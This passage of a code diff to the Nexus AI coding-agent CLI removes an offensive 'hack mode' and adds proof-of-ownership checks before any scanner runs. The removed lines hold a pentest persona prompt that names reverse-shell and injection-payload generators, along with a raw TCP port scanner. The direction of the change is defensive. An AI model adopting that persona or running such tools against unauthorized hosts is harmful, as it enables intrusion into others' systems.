           else { console.log("  " + mag("$ ") + a.command.slice(0, 100)); const r = await coderShell(a.command, cwd); result = (r.code ? "exit " + r.code + "\n" : "") + (r.output || "(no output)"); if (r.output && !printMode) console.log(r.output.split("\n").slice(0, 8).map((l) => "    " + gray(l)).join("\n") + (r.output.split("\n").length > 8 ? "\n    " + gray("... +" + (r.output.split("\n").length - 8) + " more lines") : "")); }
         }
         else { result = "error: unknown tool " + name; }
@@ -1906,9 +1856,22 @@ function readClipboard() {
 }
 
 // Run an external tool with inherited stdio (streams its output live). Used by
-// the nmap / nuclei / hashcat wrappers.
-function runTool(bin, args) { return new Promise((res) => { let p; try { p = spawn(bin, args, { stdio: "inherit" }); } catch (e) { console.log(red(bin + ": " + e.message)); return res(1); } p.on("close", (c) => res(c || 0)); p.on("error", (e) => { console.log(red(bin + ": " + e.message)); res(1); }); }); }
+// the nmap / nuclei wrappers.
+function runTool(bin, args) { return new Promise((res) => { let p; try { p = spawn(bin, args, { stdio: bin === "nuclei" ? ["ignore", "inherit", "inherit"] : "inherit" }); } catch (e) { console.log(red(bin + ": " + e.message)); return res(1); } p.on("close", (c) => res(c || 0)); p.on("error", (e) => { console.log(red(bin + ": " + e.message)); res(1); }); }); }
 
+// subrecon probes every subdomain crt.sh lists: keep only the ones covered by a proof of
+// ownership (a DNS proof covers subdomains, a file proof only its own host), then the
+// engagement scope filter when one is set. -> async (hosts) => { allowed, dropped }
+function ownedFilter(scopeFilter, eng) {
+  return async (hosts) => {
+    const own = require("./lib/governance/default-guard").defaultOwnership(), allowed = [], dropped = [];
+    for (const h of hosts) ((await own.check(h)).allow ? allowed : dropped).push(h);
+    if (eng && dropped.length) require("./lib/governance/engagement-gate").auditOwnership(eng, { event: "ownership_filter", tool: "subrecon", allowedCount: allowed.length, dropped });
+    if (!scopeFilter) return { allowed, dropped };
+    const f = await scopeFilter(allowed);
+    return { allowed: f.allowed, dropped: dropped.concat(f.dropped) };
+  };
+}
 // Chained recon: passive subdomains (crt.sh) -> resolve A -> live HTTP probe.
 // Reuses the existing subs()/headers() primitives; concurrency-capped.
 async function subrecon(domain, filter) {
@@ -1918,8 +1881,8 @@ async function subrecon(domain, filter) {
   let list = [];
   try { const r = await subs(domain); if (Array.isArray(r)) list = r; else if (r && r.err) { console.log(r.err); return; } } catch (e) { console.log(red(String((e && e.message) || e))); return; }
   list = [...new Set(list.map((s) => String(s).trim().toLowerCase()).filter(Boolean))];
-  if (filter) { const f = filter(list); list = f.allowed; if (f.dropped.length) console.log(yellow("  " + f.dropped.length + " discovered host(s) are outside the authorized scope and were NOT probed")); }
-  if (!list.length) { console.log(gray("no in-scope subdomains found via crt.sh")); return; }
+  if (filter) { const f = await filter(list); list = f.allowed; if (f.dropped.length) console.log(yellow("  " + f.dropped.length + " discovered host(s) are not covered by your proof of ownership (or the engagement scope) and were NOT probed")); }
+  if (!list.length) { console.log(gray("no subdomains you have proven you own were found via crt.sh")); return; }
   const cap = 80, targets = list.slice(0, cap);
   console.log(gray(list.length + " found" + (list.length > cap ? " · probing first " + cap : "") + " …\n"));
   const dnsp = require("dns").promises;
@@ -2295,6 +2258,8 @@ const { scanSecrets, maskSecrets, classifyDanger, compactOutput } = require("./l
 const { isExecTool, isPlanBlocked, execCommand } = require("./lib/nexus/tool-gates");
 // SSRF guard for http_fetch — reuse the default-posture local-target classifier.
 const { isLocalTarget: _ssrfLocal } = require("./lib/governance/default-guard");
+// scanners started from a shell (run_command and every exec tool, the ! escape) need proof of ownership
+const ScanGuard = require("./lib/governance/shell-scan-guard");
 // ---- permission rules (allow/deny) — a Claude-Code-style allowlist for the local agent ----
 // A rule is "tool", "tool:glob" (glob on the command/path/url), or "Bash(glob)" (= run_command),
 // plus "*" wildcard. deny wins over allow; an allow rule auto-approves & bypasses the Darknode guard.
@@ -2613,7 +2578,8 @@ async function ollamaExec(model, task, ctx, cwd, signal) {
       : null;
     let _pblk = null;
     if (_pa) { let pc = policyCheck(policy, _pa); if (pc.allow && _pa.from) pc = policyCheck(policy, { type: "move", path: _pa.from, cwd }); if (!pc.allow) _pblk = pc.reason; }
-    if (!_pblk && isExecTool(name) && name !== "run_command") { const dg = classifyDanger(execCommand(name, a) || ""); if (dg.level === "block") _pblk = dg.why; } // run_command is checked in its branch below; bisect/shrink/verify run a command too
+    if (!_pblk && isExecTool(name) && name !== "run_command") { const dg = classifyDanger(execCommand(name, a) || ""); if (dg.level === "block") _pblk = dg.why; }
+    if (!_pblk && isExecTool(name)) { const _sg = await ScanGuard.checkCommand(execCommand(name, a) || "", { entry: name === "run_command" ? "run_command" : "agent:" + name }); if (!_sg.allow) _pblk = ScanGuard.describe(_sg); } // scanners need proof of ownership // run_command is checked in its branch below; bisect/shrink/verify run a command too
     if (!_pblk && name === "write_file" && policy.blockSecrets) { const _sec = scanSecrets(a && a.content == null ? "" : a.content); if (_sec.length) _pblk = "file contains " + _sec.join(", ") + " (policy.blockSecrets)"; }
     if (_pblk) { result = "blocked: policy — " + _pblk; console.log("    " + red("blocked: ") + _pblk); if (policy.audit) try { auditLog(cwd, { engine: "ollama", tool: name, path: _pa.path, cmd: _pa.command, status: "blocked", reason: _pblk }); } catch (_) {} }
     else try {
@@ -2842,7 +2808,7 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
     // reached 726 turns / 794K context / one context that never reset).
     let carryNote = "";
     let localReplay = []; // ollama history rebuilt from a restored transcript (oMsgs itself is never persisted)
-    let expanded = false, mode = 1, runningShells = 0, activeAgents = 0, scroll = 0, menuSel = 0, mouseOn = false, hack = false; let _lastEscTs = 0;
+    let expanded = false, mode = 1, runningShells = 0, activeAgents = 0, scroll = 0, menuSel = 0, mouseOn = false; let _lastEscTs = 0;
     // ---- Agents panel (lib/cli/agents.js): a live list of sub-agents under the
     // prompt bar. `agents` is the registry (one entry per sub-agent, kept after
     // it finishes); `agentSel` is the focused row while the panel has the
@@ -2910,14 +2876,14 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
     // We never HIDE them (that would make Nexus look smaller) — we mark the ones
     // the current model can't use, in red, so the surface is always honest.
     const CAP_ENGINES = (cap) => ENGINE_ORDER.filter((e) => engineCap(e, cap)); // which engines support a capability
-    const CMD_CAP = { "/effort": "effort", "/fallback": "fallbackModel", "/cowork": "cowork", "/style": "appendSystemPrompt", "/hack": "appendSystemPrompt" };
+    const CMD_CAP = { "/effort": "effort", "/fallback": "fallbackModel", "/cowork": "cowork", "/style": "appendSystemPrompt" };
     const cmdOkFor = (name) => { const c = CMD_CAP[name]; return !c || engineCap(engine, c); }; // is this command usable on the current engine?
     const CAP_DESC = [ // human labels for /compat, in display order
       ["model", "model selection", "/model · /models"],
       ["effort", "thinking effort", "/effort · /god-prompt"],
       ["fallbackModel", "fallback model on rate-limit", "/fallback"],
       ["cowork", "cheap-worker delegation", "/cowork · /cheap"],
-      ["appendSystemPrompt", "system-prompt injection (styles, hack, policy, project memory)", "/style · /hack"],
+      ["appendSystemPrompt", "system-prompt injection (styles, policy, project memory)", "/style"],
       ["maxBudget", "hard budget cap enforced by the engine", "/budget"],
       ["disallowedTools", "tool restriction for plan-mode enforcement", "plan mode (shift+tab)"],
     ];
@@ -3012,7 +2978,9 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
     // next prompt carries it into the model's context — like Claude Code's bash
     // mode, where what you run with ! becomes something the agent can act on.
     let bangLog = [];
-    const runBang = (c) => { const dg = classifyDanger(c); if (dg.level !== "ok" && guard !== "off") transcript.push({ role: "system", text: "Darknode: this looks destructive (" + dg.why + ") — running it because you typed it directly" }); const blk = { role: "system", text: "$ " + c + "\nrunning…" }; transcript.push(blk); busy = true; ctl = makeCtl(); scroll = 0; render(); const lt = Tail.createTail(); coderShell(c, cwd, { ctl, onData: (d) => { Tail.pushTail(lt, d); blk.text = "$ " + c + "\n" + (Tail.tailLines(lt, 6).join("\n") || "running…"); renderSoon(); } }).then((r) => { const o = (r.output || "").replace(/[ \t\r\n]+$/, "").split("\n").map((l) => { l = l.replace(/\r+$/, ""); const k = l.lastIndexOf("\r"); return k >= 0 ? l.slice(k + 1) : l; }).join("\n"); /* a \r progress bar keeps its last frame */ blk.text = "$ " + c + "\n" + (o || "(no output)") + (r.code ? "\n[exit " + r.code + "]" : ""); bangLog.push({ cmd: c, output: o.length > 2000 ? o.slice(0, 2000) + "\n…[truncated]" : o, code: r.code }); if (bangLog.length > 10) bangLog.splice(0, bangLog.length - 10); busy = false; ctl = null; render(); }).catch((e) => { const msg = "error: " + (e && e.message || e); blk.text = "$ " + c + "\n" + msg; bangLog.push({ cmd: c, output: msg, code: 1 }); if (bangLog.length > 10) bangLog.splice(0, bangLog.length - 10); busy = false; ctl = null; render(); }); };
+    // a scanner typed after ! needs proof of ownership like any other run
+    const runBang = (c) => { ScanGuard.checkCommand(c, { entry: "!" }).then((sg) => { if (sg.allow) return runBangNow(c); transcript.push({ role: "system", text: "$ " + c + "\n" + ScanGuard.describe(sg) }); scroll = 0; render(); }, () => { transcript.push({ role: "system", text: "$ " + c + "\nrefused: the scanner check failed" }); render(); }); };
+    const runBangNow = (c) => { const dg = classifyDanger(c); if (dg.level !== "ok" && guard !== "off") transcript.push({ role: "system", text: "Darknode: this looks destructive (" + dg.why + ") — running it because you typed it directly" }); const blk = { role: "system", text: "$ " + c + "\nrunning…" }; transcript.push(blk); busy = true; ctl = makeCtl(); scroll = 0; render(); const lt = Tail.createTail(); coderShell(c, cwd, { ctl, onData: (d) => { Tail.pushTail(lt, d); blk.text = "$ " + c + "\n" + (Tail.tailLines(lt, 6).join("\n") || "running…"); renderSoon(); } }).then((r) => { const o = (r.output || "").replace(/[ \t\r\n]+$/, "").split("\n").map((l) => { l = l.replace(/\r+$/, ""); const k = l.lastIndexOf("\r"); return k >= 0 ? l.slice(k + 1) : l; }).join("\n"); /* a \r progress bar keeps its last frame */ blk.text = "$ " + c + "\n" + (o || "(no output)") + (r.code ? "\n[exit " + r.code + "]" : ""); bangLog.push({ cmd: c, output: o.length > 2000 ? o.slice(0, 2000) + "\n…[truncated]" : o, code: r.code }); if (bangLog.length > 10) bangLog.splice(0, bangLog.length - 10); busy = false; ctl = null; render(); }).catch((e) => { const msg = "error: " + (e && e.message || e); blk.text = "$ " + c + "\n" + msg; bangLog.push({ cmd: c, output: msg, code: 1 }); if (bangLog.length > 10) bangLog.splice(0, bangLog.length - 10); busy = false; ctl = null; render(); }); };
     // #note appends a durable memory to .nexus/NEXUS.md
     const addMemory = (line) => { try { const dir = ensureNexusDir(cwd); const md = path.join(dir, "NEXUS.md"); let c = ""; try { c = fs.readFileSync(md, "utf8"); } catch (_) {} fs.writeFileSync(md, addNote(c, line)); /* into the ## Notes section, wherever it sits */ transcript.push({ role: "system", text: "remembered → .nexus/NEXUS.md: " + line }); } catch (e) { transcript.push({ role: "system", text: "could not save note: " + e.message }); } };
     // ---- ansi-aware width helpers ----
@@ -3075,8 +3043,6 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
       ["/guard", "preflight destructive commands (enforce|warn|off)"], ["/sandbox", "fence engines in (Landlock): no secrets, writes only the project · /sandbox auto|always|off"], ["/acp", "ACP engines (opencode, gemini): live tool cards, they ask before acting · /acp auto|off"], ["/permissions", "allow/deny tool rules — /allow /deny <rule>"], ["/impact", "same as /savings — cost-savings analysis"], ["/savings", "cross-session cost-savings analysis + 30d projection"], ["/cache", "serve exact-repeat read-only answers free (on/off/clear)"], ["/models", "list cloud & local models"], ["/api", "drive ANY model via an OpenAI-compatible API (OpenRouter, Groq, …)"], ["/recent", "recently changed files"], ["/keys", "keyboard shortcuts"], ["/docs", "Nexus docs: /docs <topic> or /docs <words> to search every command & key"], ["/gaps", "list TODO/FIXME markers · /gaps plan"], ["/dream", "consolidate the session into NEXUS.md memory"],
       ["/tree", "show the project file tree"], ["/theme", "change the color theme"],
       ["/color", "set the accent color · /color <name|0-255|#hex> · /color reset"], ["/colors", "list accent colors"], ["/gradient", "set the logo gradient · /gradient <theme|reset>"], ["/mouse", "toggle mouse capture · /mouse off to select & copy text"],
-      ["/hack", "offensive-security mode — pentest/CTF persona + the Darknode toolkit"],
-      ["/pentest", "HYDRA — interactive AI-assisted penetration testing · /pentest <target> [--authorized] (public targets need --authorized)"],
       ["/ai-prompt", "AI rewrites & sharpens your prompt, then loads it to edit/send"],
       ["/offline", "local-only privacy lock · /offline on|off"],
       ["/todo", "scan the project for TODO/FIXME/HACK markers (/todo <TAG> filters)"],
@@ -3142,7 +3108,6 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
     const styleMap = allStyles(path.join(cwd, ".nexus", "styles")); // built-in + custom output styles
     const styleDir = (n) => styleMap[n] || "";
     if (style !== "default" && styleMap[style] === undefined) style = "default"; // a saved style this project doesn't have (or an old bad value) would show in the status bar while doing nothing
-    const HACK_DIR = "HACK MODE: act as a senior offensive-security engineer on an AUTHORIZED engagement (pentest / red-team / CTF / the operator's own lab). Work the kill-chain — recon, enumeration, vuln analysis, exploitation, post-exploitation, and defensive remediation — and reach for the built-in Darknode toolkit via run_command (on PATH as `darknode`): scan <host> [ports], dns, whois, headers, cert, subs, cve <product>, fuzz <url>, payloads <sqli|xss|lfi|cmdi|ssti|ssrf>, revshell <lang> <ip> <port>, dorks <domain>, encode/decode, hash, entropy, totp, jwt <token>, ports, ipinfo, myip — chaining them with your own commands. Explain each step and the finding it yields, and note the defensive fix. Operate ONLY on systems the operator owns or is explicitly authorized to test; if a target is out of scope or clearly not theirs, refuse and say why.";
     // Surgical-edit directive — a LOSSLESS token saver (no quality cost: the edit
     // engine errors on an ambiguous find rather than mis-applying, so a too-short
     // anchor just retries). Keeps diffs minimal instead of rewriting whole lines.
@@ -3634,7 +3599,6 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
       if (cowork.on) parts.push(mag("cowork " + cowork.strong.replace(/^claude-|-\d.*$/g, "") + "→" + cowork.weak.replace(/^claude-|-\d.*$/g, "")));
       if (lean) parts.push(green("lean"));
       if (style && style !== "default") parts.push(cyan("style:" + style));
-      if (hack) parts.push(red("HACK"));
       if (fallback) parts.push(gray("fb:" + fallback.replace(/^claude-|-\d.*$/g, "")));
       return asParts ? parts : parts.join(gray("  ·  "));
     };
@@ -3691,7 +3655,6 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
       "/marketplace": () => [["list", "installed packages"], ["install", "install from path/URL"], ["remove", "uninstall a package"], ["init", "scaffold a publishable package"]],
       "/cron": () => [["list", "show scheduled jobs"], ["add", "schedule a new job"], ["remove", "delete a job"], ["enable", "enable a job"], ["disable", "pause a job"], ["run", "run a job now"]],
       "/mcp": () => [["catalog", "browse available servers"], ["add", "connect a server"], ["remove", "disconnect a server"], ["connect", "reconnect all"]],
-      "/hack": () => [],
       "/mode": () => [["power", "most capable settings this model supports"], ["cost", "lowest spend"], ["speed", "fastest turns"], ["reset", "back to defaults"]],
       "/autocompact": () => [["auto", "Nexus picks when to shrink"], ["off", "only when the context overflows"], ["40k", "or any token amount"]],
       "/autoupdate": () => [["on", "update on launch"], ["check", "just say when one is out"], ["off", "never check"]],
@@ -4082,7 +4045,6 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
           case "/title": return autoTitle;
           case "/redact": return redact;
           case "/cheap": return !!(cacheOn && tightEdits && cheapSide);
-          case "/hack": return hack;
           case "/cowork": return !!cowork.on;
           case "/fallback": return !!fallback;
           case "/autocompact": return autoCompact;
@@ -4266,6 +4228,7 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
         return {};
       };
       const decide = async (tc) => {
+        if (tc.kind === "execute" && Acp.commandOf(tc)) { const _sg = await ScanGuard.checkCommand(Acp.commandOf(tc), { entry: "acp" }); if (!_sg.allow) { settle(cardOf(tc), false, _sg.reason); transcript.push({ role: "system", text: "refused: " + _sg.reason }); renderSoon(); return "reject"; } } // scanners need proof of ownership
         const pol = Acp.policyFor(mode, tc, check), c = cardOf(tc);
         if (pol.decision === "reject") { settle(c, false, pol.why); if (!/^plan mode/.test(pol.why || "")) transcript.push({ role: "system", text: pol.why }); renderSoon(); return "reject"; }
         if (pol.decision === "ask") {
@@ -4306,7 +4269,7 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
     // idle refresh for the prompt-cache chip: re-render only when its text changes (minute steps, then seconds in the last minute)
     // Everything a claude launch depends on besides the prompt. Keep-warm rebuilds it to check
     // that the next real message would still match the cached prefix it is about to refresh.
-    const claudeOpts = (resume) => ({ resume, model: cowork.on ? cowork.strong : ((sess.userModel && sess.model && sess.model !== engine) ? sess.model : undefined), small: cowork.on && cowork.weakKind === "claude" ? cowork.weak : undefined, effort: effort || undefined, cheap: !!(cacheOn && tightEdits && cheapSide), skillOverrides: cacheOn && tightEdits && cheapSide ? Cheap.overridesFor(NHOME, cwd) : null, appendSystemPrompt: require("./lib/nexus/bg-cutoff").HOST_NOTE + "\n" + ((nexusMd ? "Project (.nexus/NEXUS.md):\n" + nexusMd.slice(0, 1000) : "") + (tightEdits ? "\n" + TIGHT_DIR : "") + (minimizeCalls ? "\nMinimize tool calls: chain shell commands, read only needed lines, never re-read after write. 2-5 calls for simple tasks." : "") + (lean ? "\nTerse output, no preamble." : "") + (styleDir(style) ? "\n" + styleDir(style) : "") + (hack ? "\n" + HACK_DIR : "") + policyPrompt() + ASK_ENGINE_NOTE) || undefined, mcpConfigPath: engineMcpConfigPath(mode === 2), readonly: mode === 2, fallbackModel: fallback || undefined, maxBudgetUsd: costCap ? Math.max(0.01, costCap - sess.cost).toFixed(2) : undefined, disallow: mode === 2 ? READONLY_TOOLS : undefined, sandbox: sbxOpts() || undefined });
+    const claudeOpts = (resume) => ({ resume, model: cowork.on ? cowork.strong : ((sess.userModel && sess.model && sess.model !== engine) ? sess.model : undefined), small: cowork.on && cowork.weakKind === "claude" ? cowork.weak : undefined, effort: effort || undefined, cheap: !!(cacheOn && tightEdits && cheapSide), skillOverrides: cacheOn && tightEdits && cheapSide ? Cheap.overridesFor(NHOME, cwd) : null, appendSystemPrompt: require("./lib/nexus/bg-cutoff").HOST_NOTE + "\n" + ((nexusMd ? "Project (.nexus/NEXUS.md):\n" + nexusMd.slice(0, 1000) : "") + (tightEdits ? "\n" + TIGHT_DIR : "") + (minimizeCalls ? "\nMinimize tool calls: chain shell commands, read only needed lines, never re-read after write. 2-5 calls for simple tasks." : "") + (lean ? "\nTerse output, no preamble." : "") + (styleDir(style) ? "\n" + styleDir(style) : "") + policyPrompt() + ASK_ENGINE_NOTE) || undefined, mcpConfigPath: engineMcpConfigPath(mode === 2), readonly: mode === 2, fallbackModel: fallback || undefined, maxBudgetUsd: costCap ? Math.max(0.01, costCap - sess.cost).toFixed(2) : undefined, disallow: mode === 2 ? READONLY_TOOLS : undefined, sandbox: sbxOpts() || undefined });
     // /cheap keep-warm: refresh a 1-hour cache just before it expires while you are away
     const keepWarm = () => {
       if (warming || !lastClaudeOpts || !Cheap.keepWarmDue({ cheap: !!(cacheOn && tightEdits && cheapSide), engine, sid: claudeSid, busy, lastAt: cacheWarm.lastAt, ttl: cacheWarm.ttl, now: Date.now(), lastHumanAt: lastAskAt, ctxTok: sess.ctxUsed })) return;
@@ -4715,7 +4678,7 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
       } else { // ollama — LOCAL agent with full device access (read/write/edit/list/run_command)
         const mcps = mcpToolList();
         const extra = (mcps.length ? " MCP tools: " + mcps.map((m) => m.full + " — " + oneline(m.desc, 40)).join("; ") + "." : "") + " spawn_agents{tasks:[\"...\",\"...\"]} runs several INDEPENDENT sub-tasks in parallel via sub-agents and returns all their results — use it to split big work.";
-        if (oMsgs.length === 1) oMsgs[0].content = "Nexus agent (cwd " + cwd + "). One action/step. Tools: read_file{path,offset?,limit?} write_file{path,content} edit_file{path,find,replace} multi_edit{path,edits:[{find,replace}]} apply_patch{patch} list_dir{path?} run_command{command} run_background{command} check_background{id?} stop_background{id} search{pattern,path?} find{glob,path?} http_fetch{url,method?} web_search{query} view_image{path} todo_write{todos} sysinfo{} list_processes{filter?} make_dir{path} move{from,to} copy{from,to} delete{path} repo_map{} find_symbol{name} find_references{name,path?,context?} module_graph{path?} outline{path} verify{kind?} git_tool{op,path?,ref?} lint_format{check?,path?} notebook_edit{path,op,index?,source?} remember{text} discover{query} batch{ops:[{op,path?,pattern?,glob?}]} invariants{} attest{claims?} bisect{test?} explain_break{output?} shrink{test?,paths?} ask_user{question,options:[\"A\",\"B\"]}." + extra + " repo_map{} returns a ranked file+symbol map to get oriented fast; find_symbol{name} jumps to where a function/class is defined; find_references{name} is the reverse — every USAGE/caller of a symbol across the repo, grouped by file with line numbers (def/import/usage tagged), for impact analysis before you rename, change a signature, or delete something. module_graph{path?} is the file-level view: what imports a file and what it imports (its blast radius), or a project summary of the most-imported files + entry points when path is omitted. outline{path} lists one file's functions/classes/types in order with line numbers to get oriented fast. batch{ops} runs several READ-ONLY lookups (op:read/search/glob/list) in ONE call and returns them all together — prefer it over firing many separate read_file/search/find calls when investigating, to save round-trips and tokens. multi_edit makes several edits to one file atomically; apply_patch applies a unified diff or a *** Begin Patch envelope (anchors on context, so line numbers can drift). edit_file/multi_edit tolerate whitespace differences. verify{kind?} auto-detects and runs the project's own tests/build — call it after editing to check your work before you finish. invariants{} lints your pending diff against the repo's declared rules in .nexus/invariants.json (stray debug lines, new TODOs, new dependencies, forbidden-path edits) — call it before finishing so a reviewer-trustable gate catches mistakes tests don't. attest{claims?} reads the tamper-evident audit log and reports exactly what this run touched (files written, commands run, whether the network was used) and can prove declared claims like {\"noNetwork\":true,\"onlyPaths\":[\"src/**\"],\"noDelete\":true}. bisect{test?} binary-searches your per-turn checkpoints, restoring and testing each, to pinpoint the exact turn that broke the tests (then restores the working tree) — use it when a run ends with the tests failing and you don't know which change caused it. explain_break{output?} is the instant version: give it the failing test output and it blames the turn whose changes most likely caused it (no re-running) — a fast first guess before bisect proves it. shrink{test?,paths?} delta-debugs your OWN edits down to the minimal subset of changed files that still breaks the test, reverting the rest to baseline — use it to find the real blast radius when a run touched many files. ask_user{question,options} pauses and asks the user a question — use it ONLY when a real decision is genuinely the user's to make (ambiguous requirement, a destructive/irreversible choice, which of several approaches); never for things you can decide or look up yourself, and never more than needed. Three forms: pick-one ask_user{question,options:[\"A\",\"B\"]} returns {selected,index}; pick-many ask_user{question,options:[...],multi:true} (the user toggles several, Space to check) returns {selected:[...],indices:[...]}; free-text ask_user{question,input:true} (no options; the user types an answer) returns {answer}. git_tool{op} runs READ-ONLY structured git (op: status/log/diff/show/blame/branch) and returns a parsed object — use run_command for commits/pushes. lint_format auto-detects the project formatter and fixes code style in place (prettier/eslint/ruff/black/gofmt); pass check:true to only report. notebook_edit reads and edits Jupyter .ipynb cells structurally (op: read/edit/insert/delete) instead of hand-splicing the JSON. JSON: {\"thought\",\"action\":\"tool\",\"tool\",\"args\"} or {\"thought\",\"action\":\"final\",\"final\"}. Greetings→final." + (tightEdits ? " " + TIGHT_DIR : "") + (minimizeCalls ? " Minimize calls; chain commands." : "") + (lean ? " Terse." : "") + (styleDir(style) ? " " + styleDir(style) : "") + (hack ? " " + HACK_DIR : "") + (nexusMd ? "\n" + nexusMd : "");
+        if (oMsgs.length === 1) oMsgs[0].content = "Nexus agent (cwd " + cwd + "). One action/step. Tools: read_file{path,offset?,limit?} write_file{path,content} edit_file{path,find,replace} multi_edit{path,edits:[{find,replace}]} apply_patch{patch} list_dir{path?} run_command{command} run_background{command} check_background{id?} stop_background{id} search{pattern,path?} find{glob,path?} http_fetch{url,method?} web_search{query} view_image{path} todo_write{todos} sysinfo{} list_processes{filter?} make_dir{path} move{from,to} copy{from,to} delete{path} repo_map{} find_symbol{name} find_references{name,path?,context?} module_graph{path?} outline{path} verify{kind?} git_tool{op,path?,ref?} lint_format{check?,path?} notebook_edit{path,op,index?,source?} remember{text} discover{query} batch{ops:[{op,path?,pattern?,glob?}]} invariants{} attest{claims?} bisect{test?} explain_break{output?} shrink{test?,paths?} ask_user{question,options:[\"A\",\"B\"]}." + extra + " repo_map{} returns a ranked file+symbol map to get oriented fast; find_symbol{name} jumps to where a function/class is defined; find_references{name} is the reverse — every USAGE/caller of a symbol across the repo, grouped by file with line numbers (def/import/usage tagged), for impact analysis before you rename, change a signature, or delete something. module_graph{path?} is the file-level view: what imports a file and what it imports (its blast radius), or a project summary of the most-imported files + entry points when path is omitted. outline{path} lists one file's functions/classes/types in order with line numbers to get oriented fast. batch{ops} runs several READ-ONLY lookups (op:read/search/glob/list) in ONE call and returns them all together — prefer it over firing many separate read_file/search/find calls when investigating, to save round-trips and tokens. multi_edit makes several edits to one file atomically; apply_patch applies a unified diff or a *** Begin Patch envelope (anchors on context, so line numbers can drift). edit_file/multi_edit tolerate whitespace differences. verify{kind?} auto-detects and runs the project's own tests/build — call it after editing to check your work before you finish. invariants{} lints your pending diff against the repo's declared rules in .nexus/invariants.json (stray debug lines, new TODOs, new dependencies, forbidden-path edits) — call it before finishing so a reviewer-trustable gate catches mistakes tests don't. attest{claims?} reads the tamper-evident audit log and reports exactly what this run touched (files written, commands run, whether the network was used) and can prove declared claims like {\"noNetwork\":true,\"onlyPaths\":[\"src/**\"],\"noDelete\":true}. bisect{test?} binary-searches your per-turn checkpoints, restoring and testing each, to pinpoint the exact turn that broke the tests (then restores the working tree) — use it when a run ends with the tests failing and you don't know which change caused it. explain_break{output?} is the instant version: give it the failing test output and it blames the turn whose changes most likely caused it (no re-running) — a fast first guess before bisect proves it. shrink{test?,paths?} delta-debugs your OWN edits down to the minimal subset of changed files that still breaks the test, reverting the rest to baseline — use it to find the real blast radius when a run touched many files. ask_user{question,options} pauses and asks the user a question — use it ONLY when a real decision is genuinely the user's to make (ambiguous requirement, a destructive/irreversible choice, which of several approaches); never for things you can decide or look up yourself, and never more than needed. Three forms: pick-one ask_user{question,options:[\"A\",\"B\"]} returns {selected,index}; pick-many ask_user{question,options:[...],multi:true} (the user toggles several, Space to check) returns {selected:[...],indices:[...]}; free-text ask_user{question,input:true} (no options; the user types an answer) returns {answer}. git_tool{op} runs READ-ONLY structured git (op: status/log/diff/show/blame/branch) and returns a parsed object — use run_command for commits/pushes. lint_format auto-detects the project formatter and fixes code style in place (prettier/eslint/ruff/black/gofmt); pass check:true to only report. notebook_edit reads and edits Jupyter .ipynb cells structurally (op: read/edit/insert/delete) instead of hand-splicing the JSON. JSON: {\"thought\",\"action\":\"tool\",\"tool\",\"args\"} or {\"thought\",\"action\":\"final\",\"final\"}. Greetings→final." + (tightEdits ? " " + TIGHT_DIR : "") + (minimizeCalls ? " Minimize calls; chain commands." : "") + (lean ? " Terse." : "") + (styleDir(style) ? " " + styleDir(style) : "") + (nexusMd ? "\n" + nexusMd : "");
         if (localReplay.length) { for (const m of localReplay) oMsgs.push(m); localReplay = []; } // restored session → the local model remembers it
         if (imgAttach.length && apiConfigured()) oMsgs.push({ role: "user", content: [{ type: "text", text: promptText }].concat(imgAttach.map((im) => ({ type: "image_url", image_url: { url: "data:" + im.mime + ";base64," + im.b64 } }))) }); // OpenAI-compatible vision
         else if (imgAttach.length) oMsgs.push({ role: "user", content: promptText, images: imgAttach.map((im) => im.b64) }); // Ollama vision (llava / llama3.2-vision / …)
@@ -4793,6 +4756,7 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
               try { for (const k of ["path", "file", "to", "dest", "destination", "from", "src", "source"]) if (a[k] != null && a[k] !== "") { const real = Jail.assertInJail(a[k], cwd); a[k] = path.relative(Jail.canonical(path.resolve(cwd)), real) || "."; } }
               catch (e) { result = { error: e.message }; blocked = true; card.status = "err"; }
             }
+            if (!blocked && isExecTool(name)) { const _sg = await ScanGuard.checkCommand(execCommand(name, a) || "", { entry: name === "run_command" ? "run_command" : "agent:" + name }); if (!_sg.allow) { result = { error: ScanGuard.describe(_sg) }; blocked = true; card.status = "err"; transcript.push({ role: "system", text: "refused " + name + ": " + _sg.reason }); } } // scanners need proof of ownership, in every mode
             if (!blocked && mode === 2 && isPlanBlocked(name) && !(name === "replace_in_files" && (a.dry_run === true || a.preview === true))) { result = { error: "plan mode is on — file/system changes are blocked. Describe the plan instead, then switch mode with shift+tab to execute." }; blocked = true; card.status = "err"; }
             const _perm = permDecision(perms, name, a); // permission allowlist (/permissions)
             if (!blocked && _perm === "deny") { result = { error: "denied by a permission rule (/permissions) — the operator disallowed this. They can /allow it or run it directly." }; blocked = true; card.status = "err"; transcript.push({ role: "system", text: "permission rule denied " + name + (a.command ? " (" + oneline(a.command, 40) + ")" : a.path ? " (" + a.path + ")" : "") }); }
@@ -5018,12 +4982,8 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
           try { saveSession(); } catch (_) {} render();
         }).catch(() => { regs.forEach((rg) => { if (rg.status === "run") finishAgent(rg, "fail", "(failed)"); }); activeAgents = 0; busy = false; ctl = null; render(); });
     };
-    // quick TCP connect scan (Nexus ships with the Darknode security toolkit)
-    const quickScan = (host, ports) => new Promise((resolve) => {
-      const net = require("net"); const open = []; let done = 0;
-      if (!ports.length) return resolve([]);
-      ports.forEach((port) => { const sk = new net.Socket(); sk.setTimeout(1200); sk.once("connect", () => { open.push(port); sk.destroy(); }).once("timeout", () => sk.destroy()).once("error", (e) => { if (e && (e.code === "ENOTFOUND" || e.code === "EAI_AGAIN")) open.unresolved = true; }).once("close", () => { if (++done === ports.length) resolve(open.sort((x, y) => x - y)); }); try { sk.connect(port, host); } catch (_) { if (++done === ports.length) resolve(open); } });
-    });
+    // quick TCP connect scan (lib/toolkit/scanners.js: checks proof of ownership before any connection)
+    const quickScan = (host, ports) => Scanners.quickScan(host, ports, { entry: "/scan" });
